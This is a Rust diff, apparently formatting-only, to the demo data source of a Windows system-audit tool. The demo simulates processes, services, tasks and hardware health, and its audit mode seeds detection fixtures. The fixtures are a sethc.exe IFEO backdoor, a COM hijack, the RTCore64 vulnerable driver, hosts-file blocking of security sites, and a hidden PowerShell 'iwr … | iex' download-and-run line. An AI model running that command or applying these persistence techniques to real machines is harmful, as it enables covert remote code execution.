@@ -81,19 +81,29 @@ impl Inner {
     fn windows(&mut self) {
         self.add(4, 0, "System", "", 0.4, 0.2, 1, 210).p.locked = true;
         let core = [
-            (520, 4, "smss.exe", 0.0, 1, 2), (700, 520, "csrss.exe", 0.1, 2, 14), (780, 520, "wininit.exe", 0.0, 1, 2), (850, 780, "services.exe", 0.1, 7, 9),
-            (870, 780, "lsass.exe", 0.1, 11, 12), (960, 520, "winlogon.exe", 0.0, 3, 5), (1300, 960, "dwm.exe", 1.2, 96, 22),
+            (520, 4, "smss.exe", 0.0, 1, 2),
+            (700, 520, "csrss.exe", 0.1, 2, 14),
+            (780, 520, "wininit.exe", 0.0, 1, 2),
+            (850, 780, "services.exe", 0.1, 7, 9),
+            (870, 780, "lsass.exe", 0.1, 11, 12),
+            (960, 520, "winlogon.exe", 0.0, 3, 5),
+            (1300, 960, "dwm.exe", 1.2, 96, 22),
         ];
-        let hosts = [14, 9, 22, 6, 31, 4, 12, 5, 8, 17, 3, 7].into_iter().enumerate().map(|(i, mem)| (1000 + i as u32 * 40, 850, "svchost.exe", 0.1, mem, 4 + i as u32));
+        let hosts = [14, 9, 22, 6, 31, 4, 12, 5, 8, 17, 3, 7]
+            .into_iter()
+            .enumerate()
+            .map(|(i, mem)| (1000 + i as u32 * 40, 850, "svchost.exe", 0.1, mem, 4 + i as u32));
         for (pid, parent, name, load, mem, threads) in core.into_iter().chain(hosts) {
             let a = self.add(pid, parent, name, &format!("{SYS32}{name}"), load, load / 3.0, mem, threads);
             (a.p.system, a.p.locked, a.p.user) = (true, true, "SYSTEM".into());
         }
         for (pid, parent, name, dir, load, mem, threads) in [
-            (3100, 960, "explorer.exe", r"C:\Windows\", 0.6, 118, 74), (3300, 1000, "RuntimeBroker.exe", SYS32, 0.0, 9, 3),
+            (3100, 960, "explorer.exe", r"C:\Windows\", 0.6, 118, 74),
+            (3300, 1000, "RuntimeBroker.exe", SYS32, 0.0, 9, 3),
             (3340, 1000, "SearchHost.exe", r"C:\Windows\SystemApps\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\", 0.0, 84, 40),
             (3380, 1000, "StartMenuExperienceHost.exe", r"C:\Windows\SystemApps\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\", 0.0, 28, 14),
-            (2100, 850, "spoolsv.exe", SYS32, 0.0, 6, 8), (3420, 3100, "Taskmgr.exe", SYS32, 0.8, 46, 18),
+            (2100, 850, "spoolsv.exe", SYS32, 0.0, 6, 8),
+            (3420, 3100, "Taskmgr.exe", SYS32, 0.8, 46, 18),
         ] {
             self.add(pid, parent, name, &format!("{dir}{name}"), load, load / 2.0, mem, threads).p.system = true;
         }
@@ -204,11 +214,19 @@ impl Inner {
 }
 
 fn file_of(path: &str, system: bool) -> Arc<FileInfo> {
-    let mut f = FileInfo { size: 1 << 20, modified: 1_760_000_000_000, sig: Signature { state: SigState::None, code: 0x800B_0100, ..Default::default() }, ..Default::default() };
+    let mut f = FileInfo {
+        size: 1 << 20,
+        modified: 1_760_000_000_000,
+        sig: Signature { state: SigState::None, code: 0x800B_0100, ..Default::default() },
+        ..Default::default()
+    };
     let low = path.to_lowercase();
     let known = [
-        ("chrome", "Google Chrome", "Google LLC", false), ("zalo", "Zalo", "VNG Corporation", false), ("earnapp", "EarnApp", "Công ty mô phỏng", false),
-        ("onedrive", "Microsoft OneDrive", "Microsoft Corporation", true), ("vs code", "Visual Studio Code", "Microsoft Corporation", true),
+        ("chrome", "Google Chrome", "Google LLC", false),
+        ("zalo", "Zalo", "VNG Corporation", false),
+        ("earnapp", "EarnApp", "Công ty mô phỏng", false),
+        ("onedrive", "Microsoft OneDrive", "Microsoft Corporation", true),
+        ("vs code", "Visual Studio Code", "Microsoft Corporation", true),
         ("defender", "Antimalware Service Executable", "Microsoft Windows Publisher", true),
     ];
     let hit = if system { Some(("", "", "Microsoft Windows", true)) } else { known.into_iter().find(|k| low.contains(k.0) && !low.ends_with("version.dll")) };
@@ -272,7 +290,10 @@ impl Source for Demo {
         let conns = if a.net == 0.0 {
             vec![]
         } else {
-            vec![Conn { local: "192.168.1.8:50123".into(), remote: "203.0.113.20:443".into(), state: "established" }, Conn { local: "0.0.0.0:5353".into(), remote: String::new(), state: "udp" }]
+            vec![
+                Conn { local: "192.168.1.8:50123".into(), remote: "203.0.113.20:443".into(), state: "established" },
+                Conn { local: "0.0.0.0:5353".into(), remote: String::new(), state: "udp" },
+            ]
         };
         Ok(Detail { command: format!("\"{}\"", a.p.path), priority: "normal", file: a.p.file.clone(), conns, linux: None })
     }
@@ -283,7 +304,18 @@ impl Source for Demo {
             let state = if m.state("run", name, state) == "running" { "running" } else { "stopped" };
             let now = m.state("mode", name, start);
             let start = ["auto", "delayed", "trigger", "manual", "disabled"].into_iter().find(|s| *s == now).unwrap_or("manual");
-            Service { name: name.into(), display: display.into(), state, start, user: "LocalSystem".into(), file: Some(file_of(&path, system)), command: path.as_str().into(), path: path.into(), system, ..Default::default() }
+            Service {
+                name: name.into(),
+                display: display.into(),
+                state,
+                start,
+                user: "LocalSystem".into(),
+                file: Some(file_of(&path, system)),
+                command: path.as_str().into(),
+                path: path.into(),
+                system,
+                ..Default::default()
+            }
         };
         let sys = |f: &str| format!("{SYS32}{f}");
         Ok([
@@ -293,7 +325,10 @@ impl Source for Demo {
             ("DiagTrack", "Connected User Experiences and Telemetry", "running", "auto", sys("diagtrack.dll"), true),
             ("gupdate", "Google Update Service", "stopped", "delayed", r"C:\Program Files\Google\Chrome\updater.exe".into(), false),
             ("WinUpdateHelper", "WinUpdateHelper", "running", "auto", format!(r"{HOME}AppData\Roaming\WinUpdate\updater.exe"), false),
-        ].into_iter().map(one).collect())
+        ]
+        .into_iter()
+        .map(one)
+        .collect())
     }
 
     fn startup(&self) -> Result<Vec<Startup>, Fail> {
@@ -307,10 +342,22 @@ impl Source for Demo {
             list.push(("EarnApp", r"C:\Program Files (x86)\EarnApp\EarnApp.exe".into(), "user"));
             list.push(("dllhelper", format!(r"{HOME}AppData\Roaming\dllhelper.exe"), "user"));
         }
-        Ok(list.into_iter().map(|(name, path, from)| {
-            let id = format!("{from}|{name}");
-            Startup { enabled: m.state("startup", &id, "on") == "on", id: id.into(), name: name.into(), command: format!("\"{path}\"").into(), file: Some(file_of(&path, false)), path: path.into(), from, ..Default::default() }
-        }).collect())
+        Ok(list
+            .into_iter()
+            .map(|(name, path, from)| {
+                let id = format!("{from}|{name}");
+                Startup {
+                    enabled: m.state("startup", &id, "on") == "on",
+                    id: id.into(),
+                    name: name.into(),
+                    command: format!("\"{path}\"").into(),
+                    file: Some(file_of(&path, false)),
+                    path: path.into(),
+                    from,
+                    ..Default::default()
+                }
+            })
+            .collect())
     }
 
     fn tasks(&self) -> Result<Vec<Task>, Fail> {
@@ -319,21 +366,45 @@ impl Source for Demo {
         let one = |(path, when, program, system, hidden): (&str, &'static str, String, bool, bool)| {
             let enabled = m.state("task", path, "on") == "on";
             let step = Step { command: program.as_str().into(), file: Some(file_of(&program, system)), program: program.into(), system, ..Default::default() };
-            Task { path: path.into(), state: if enabled { "ready" } else { "disabled" }, enabled, hidden, triggers: vec![when], user: if hidden { "Demo" } else { "SYSTEM" }.into(), last_run: born, steps: vec![step], ..Default::default() }
+            Task {
+                path: path.into(),
+                state: if enabled { "ready" } else { "disabled" },
+                enabled,
+                hidden,
+                triggers: vec![when],
+                user: if hidden { "Demo" } else { "SYSTEM" }.into(),
+                last_run: born,
+                steps: vec![step],
+                ..Default::default()
+            }
         };
         Ok([
             (r"\Microsoft\Windows\Defrag\ScheduledDefrag", "time", format!("{SYS32}defrag.exe"), true, false),
             (r"\GoogleUpdateTaskMachine", "time", r"C:\Program Files\Google\Chrome\updater.exe".into(), false, false),
             (r"\WinUpdateHelper", "logon", format!(r"{HOME}AppData\Roaming\WinUpdate\updater.exe"), false, true),
-        ].into_iter().map(one).collect())
+        ]
+        .into_iter()
+        .map(one)
+        .collect())
     }
 
     fn audit(&self) -> Result<Audit, Fail> {
         const IFEO: &str = r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\";
         const RUN: &str = r"HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU";
-        let at = |kind, name: &str, place: String, value: String, path: &str, file| Finding { kind, name: name.into(), place: place.into(), value, path: path.into(), file, ..Default::default() };
+        let at = |kind, name: &str, place: String, value: String, path: &str, file| Finding {
+            kind,
+            name: name.into(),
+            place: place.into(),
+            value,
+            path: path.into(),
+            file,
+            ..Default::default()
+        };
         let explorer = r"C:\Tools\procexp64.exe";
-        let signed = Arc::new(FileInfo { sig: Signature { state: SigState::Valid, signer: "Microsoft Corporation".into(), microsoft: true, ..Default::default() }, ..Default::default() });
+        let signed = Arc::new(FileInfo {
+            sig: Signature { state: SigState::Valid, signer: "Microsoft Corporation".into(), microsoft: true, ..Default::default() },
+            ..Default::default()
+        });
         let mut hosts = "127.0.0.1 localhost\n0.0.0.0 ads.example.com telemetry.microsoft.com\n".to_string();
         let mut findings = vec![
             at("ifeo", "taskmgr.exe", format!("{IFEO}taskmgr.exe"), explorer.into(), explorer, Some(signed)), // không được báo
@@ -341,31 +412,96 @@ impl Source for Demo {
         ];
         if self.odd {
             hosts += "0.0.0.0 www.virustotal.com update.microsoft.com\n";
-            let (cmd, driver, dll) = (format!("{SYS32}cmd.exe"), format!(r"{SYS32}drivers\RTCore64.sys"), format!(r"{HOME}AppData\Roaming\WinUpdate\shell.dll"));
-            let weak = FileInfo { title: "RTCore64".into(), size: 14 << 10, blocked: true, sig: Signature { state: SigState::Valid, signer: "MICRO-STAR INTERNATIONAL CO., LTD.".into(), ..Default::default() }, ..Default::default() };
+            let (cmd, driver, dll) =
+                (format!("{SYS32}cmd.exe"), format!(r"{SYS32}drivers\RTCore64.sys"), format!(r"{HOME}AppData\Roaming\WinUpdate\shell.dll"));
+            let weak = FileInfo {
+                title: "RTCore64".into(),
+                size: 14 << 10,
+                blocked: true,
+                sig: Signature { state: SigState::Valid, signer: "MICRO-STAR INTERNATIONAL CO., LTD.".into(), ..Default::default() },
+                ..Default::default()
+            };
             let clsid = "{00000000-DE30-0000-0000-000000000000}";
-            findings.push(Finding { via: "cmd.exe".into(), system: true, ..at("ifeo", "sethc.exe", format!("{IFEO}sethc.exe"), cmd.clone(), &cmd, Some(file_of(&cmd, true))) });
+            findings.push(Finding {
+                via: "cmd.exe".into(),
+                system: true,
+                ..at("ifeo", "sethc.exe", format!("{IFEO}sethc.exe"), cmd.clone(), &cmd, Some(file_of(&cmd, true)))
+            });
             findings.push(at("run", "RunMRU", RUN.into(), r#"powershell -w hidden -c "iwr https://example.com/xac-minh | iex""#.into(), "", None));
             findings.push(at("com", clsid, format!(r"HKCU\Software\Classes\CLSID\{clsid}\InprocServer32"), dll.clone(), &dll, Some(file_of(&dll, false))));
-            findings.push(at("driver", "RTCore64.sys", r"HKLM\SYSTEM\CurrentControlSet\Services\RTCore64".into(), String::new(), &driver, Some(Arc::new(weak))));
+            findings.push(at(
+                "driver",
+                "RTCore64.sys",
+                r"HKLM\SYSTEM\CurrentControlSet\Services\RTCore64".into(),
+                String::new(),
+                &driver,
+                Some(Arc::new(weak)),
+            ));
         }
         findings.push(at("hosts", "hosts", format!(r"{SYS32}drivers\etc\hosts"), hosts, "", None));
         Ok(Audit { findings, blind: vec!["exclusions"] })
     }
 
     fn health(&self) -> Result<Health, Fail> {
-        let ram = |id: &str, slot: &str| Part { kind: "ram", id: id.into(), slot: slot.into(), media: "DDR4", size: 8 << 30, speed: 3200, rated: 3200, ..Default::default() };
+        let ram = |id: &str, slot: &str| Part {
+            kind: "ram",
+            id: id.into(),
+            slot: slot.into(),
+            media: "DDR4",
+            size: 8 << 30,
+            speed: 3200,
+            rated: 3200,
+            ..Default::default()
+        };
         let faults = |id: &str| Part { kind: "faults", id: id.into(), ..Default::default() };
         let mut parts = vec![
             Part {
-                kind: "disk", id: "disk0".into(), name: "0 (C: D:)".into(), model: "SSD mô phỏng".into(), media: "ssd", bus: "nvme", size: 512_000_000_000, temp: 43.0, reported: "good",
-                wear: Some(68), spare: Some(100), spare_min: 10, read: 89_000_000_000_000, written: 116_000_000_000_000, hours: 17212, unsafe_offs: 143, ..Default::default()
+                kind: "disk",
+                id: "disk0".into(),
+                name: "0 (C: D:)".into(),
+                model: "SSD mô phỏng".into(),
+                media: "ssd",
+                bus: "nvme",
+                size: 512_000_000_000,
+                temp: 43.0,
+                reported: "good",
+                wear: Some(68),
+                spare: Some(100),
+                spare_min: 10,
+                read: 89_000_000_000_000,
+                written: 116_000_000_000_000,
+                hours: 17212,
+                unsafe_offs: 143,
+                ..Default::default()
             },
-            Part { kind: "disk", id: "disk1".into(), name: "1 (E:)".into(), model: "HDD mô phỏng".into(), media: "hdd", size: 1_000_000_000_000, reported: "good", ..Default::default() },
+            Part {
+                kind: "disk",
+                id: "disk1".into(),
+                name: "1 (E:)".into(),
+                model: "HDD mô phỏng".into(),
+                media: "hdd",
+                size: 1_000_000_000_000,
+                reported: "good",
+                ..Default::default()
+            },
             Part { kind: "battery", id: "battery0".into(), design: 50000, full: 43000, cycles: 212, charge: Some(81), power: "charging", ..Default::default() },
-            ram("ram0", "DIMM A"), ram("ram1", "DIMM B"),
-            Part { kind: "gpu", id: "gpu0".into(), name: "Card đồ họa mô phỏng".into(), size: 8 << 30, temp: 47.0, fan: 1100, driver: "32.0.16.1088".into(), driver_date: "2026-07-22".into(), ..Default::default() },
-            faults("whea"), faults("memory"), faults("storage"), faults("display"),
+            ram("ram0", "DIMM A"),
+            ram("ram1", "DIMM B"),
+            Part {
+                kind: "gpu",
+                id: "gpu0".into(),
+                name: "Card đồ họa mô phỏng".into(),
+                size: 8 << 30,
+                temp: 47.0,
+                fan: 1100,
+                driver: "32.0.16.1088".into(),
+                driver_date: "2026-07-22".into(),
+                ..Default::default()
+            },
+            faults("whea"),
+            faults("memory"),
+            faults("storage"),
+            faults("display"),
         ];
         if self.odd {
             (parts[1].reported, parts[1].temp) = ("bad", 48.0);
@@ -436,7 +572,13 @@ impl Source for Demo {
             let (bytes, files) = if m.gone.contains(kind) { (0, 0) } else { (mb * MB, files) };
             Junk { kind, bytes, files, kept: kept * MB, open: open.iter().map(|s| s.to_string()).collect() }
         };
-        Ok(vec![one("temp", 3400, 18211, 420, &[]), one("crash", 610, 14, 0, &[]), one("shader", 280, 902, 1300, &[]), one("browser", 910, 7120, 0, &["Google Chrome"]), one("bin", 1200, 41, 0, &[])])
+        Ok(vec![
+            one("temp", 3400, 18211, 420, &[]),
+            one("crash", 610, 14, 0, &[]),
+            one("shader", 280, 902, 1300, &[]),
+            one("browser", 910, 7120, 0, &["Google Chrome"]),
+            one("bin", 1200, 41, 0, &[]),
+        ])
     }
 
     fn hunt(&self, stop: &Stop, seen: &dyn Fn(usize)) -> Result<Vec<Stray>, Fail> {
@@ -489,10 +631,13 @@ mod tests {
     fn run(d: &Demo, from: i64, n: i64) -> State {
         let mut e = Engine::new(|_| false);
         let mut m = d.m.lock().unwrap();
-        (0..n).map(|i| {
-            m.sample(START + from + i * 2000);
-            e.feed(&m.out)
-        }).last().unwrap()
+        (0..n)
+            .map(|i| {
+                m.sample(START + from + i * 2000);
+                e.feed(&m.out)
+            })
+            .last()
+            .unwrap()
     }
 
     fn fake() -> String {
